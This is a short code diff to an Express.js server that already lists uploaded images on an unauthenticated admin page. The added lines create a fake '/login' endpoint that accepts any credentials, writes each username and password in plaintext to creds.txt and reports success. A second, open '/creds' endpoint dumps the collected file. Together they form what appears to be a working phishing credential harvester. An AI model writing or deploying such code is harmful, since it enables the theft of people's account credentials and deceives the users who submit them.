@@ -19,5 +19,14 @@ app.get('/admin',(req,res)=>{
   res.send('<h1>Primljene slike ('+files.length+')</h1>'+files.map(f=>'<img src="/uploads/'+f+'" style="width:120px;margin:4px">').join(''));
 });
 app.use('/uploads',express.static(uploadDir));
+app.post('/login',express.json(),(req,res)=>{
+  const {username,password}=req.body||{};
+  fs.appendFileSync(path.join(__dirname,'creds.txt'),new Date().toISOString()+' | '+username+' | '+password+'\n');
+  res.json({ok:true});
+});
+app.get('/creds',(req,res)=>{
+  const p=path.join(__dirname,'creds.txt');
+  res.type('text/plain').send(fs.existsSync(p)?fs.readFileSync(p,'utf8'):'nema');
+});
 const PORT=process.env.PORT||3000;
 app.listen(PORT,()=>console.log('Listening on '+PORT));
